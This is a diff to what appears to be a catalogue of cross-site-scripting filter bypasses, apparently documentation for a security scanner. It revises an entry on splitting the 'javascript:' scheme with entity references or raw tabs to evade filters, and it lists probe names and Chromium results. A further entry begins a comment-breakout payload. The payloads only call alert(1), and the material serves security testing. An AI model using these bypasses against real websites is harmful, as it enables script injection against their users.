@@ -63,10 +63,10 @@
 ---
 
 9. XSS with Entity-Mangled javascript: Scheme
-- Payload: <a href="java&Tab;script:alert(1)">X</a>  |  <a href="javascript&colon;alert(1)">X</a>  |  <a href="java&#10;script:alert(1)">X</a>
-- Condition: Input reflected into a URL attribute (`href`/`src`/`action`) OR injected as a tag; the literal `javascript:` needle is filtered but char-references decode inside the attribute value
-- Case: Character references are decoded while the attribute value is tokenized — BEFORE the URL parser sees it. `&Tab;`/`&#9;`/`&#10;`/`&NewLine;` decode to TAB/LF which the URL parser strips inside a scheme (`java<TAB>script:` -> `javascript:`), and `&colon;`/`&#58;`/`&#x3a;` decode to `:` completing the scheme. Gates: named_tab/entity_tab/named_nl/entity_nl for the in-scheme break, named_colon/char_ref/hex_ref for the colon. The same forms work inside `location="…"` navigation sinks when `location=` and quotes survive.
-- Verified: Chromium — all three spellings execute `alert(1)` on click/navigation.
+- Payload: <a href="java&Tab;script:alert(1)">X</a>  |  <a href="java&#x09;script:alert(1)">X</a>  |  <a href="java&NewLine;script:alert(1)">X</a>  |  href="java<TAB>script:alert(1)" (raw TAB)  |  location='java<TAB>script:alert\x281\x29' (JS-string nav sink)
+- Condition: Input reflected into a URL attribute (`href`/`src`/`action`) OR injected as a tag; the literal `javascript:` needle is filtered (`javascript_proto` fails) but a split spelling survives — one probe per spelling: `java_tab_ent` (`&Tab;`), `java_nl_ent` (`&NewLine;`), `java_tab_ref` (`&#x09;`), `java_nl_ref` (`&#x0A;`), `java_raw_tab` (literal TAB), `java_raw_nl` (literal LF). Raw-whitespace spellings additionally require a *quoted* attribute value (whitespace terminates unquoted values); raw TAB is the only spelling legal inside JS string literals (raw LF terminates the literal), so `location=` sinks only emit `java_raw_tab`.
+- Case: Character references are decoded while the attribute value is tokenized — BEFORE the URL parser sees it. `&Tab;`/`&#x09;`/`&NewLine;` decode to TAB/LF which the URL parser strips inside a scheme (`java<TAB>script:` -> `javascript:`). Emitted only in the `javascript_proto` BLOCKED branch (`JAVA_SPLIT_PROTOS`); the verifier normalizes `[\t\n\r]` out of URL attributes before the scheme check, mirroring parser behavior. NOT emitted — `java%09script:`/`java%0ascript:`/`javascript%3a` verified dead in Chromium (resolves as `http:` — `%` ends scheme parsing); `&colon;`/`&#58;` excluded by request.
+- Verified: Chromium — `java&Tab;script:` and raw-TAB spellings execute `alert(1)` on click/navigation.
 
 10. Abrupt HTML Comment Close `--!>` Breakout
 - Payload: --!><svg onload=alert(1)>   (input reflected inside `<!-- … -->`)
